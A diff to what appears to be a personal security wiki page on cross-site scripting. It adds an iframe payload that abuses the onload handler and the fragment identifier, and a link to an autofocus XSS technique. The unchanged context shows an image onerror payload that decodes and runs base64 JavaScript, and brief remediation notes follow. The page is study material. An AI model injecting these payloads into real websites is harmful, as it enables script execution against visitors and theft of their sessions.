@@ -17,6 +17,11 @@ A [[Security Vulnerability|Vulnerability]] that allows injection of javascript f
 ```js
 <img src="x" onerror="eval(atob("YOURBASE64HERE"))>
 ```
+# IFrame XSS with Fragment Identifier
+- If you want to redirect and also include [[Fragment Identifier]] as well.
+```js
+<iframe src="https://yoursite/#" onload="this.src+='stuff-after-fragment'"></iframe>
+```
 # Techniques
 - [[XSS Evasion Techniques]]
 - [[XSS Classic Img OnError]]
@@ -32,6 +37,7 @@ A [[Security Vulnerability|Vulnerability]] that allows injection of javascript f
 - [[HTML Smuggling Auto Download]]
 - [[Angular ng-app XSS]]
 - [[Eval XSS]]
+- [[XSS Input Autofocus XSS]]
 # Remediation
 - Disabling all javascript. May be unpleasant as most webpages require javascript to function
 - Setup input validation
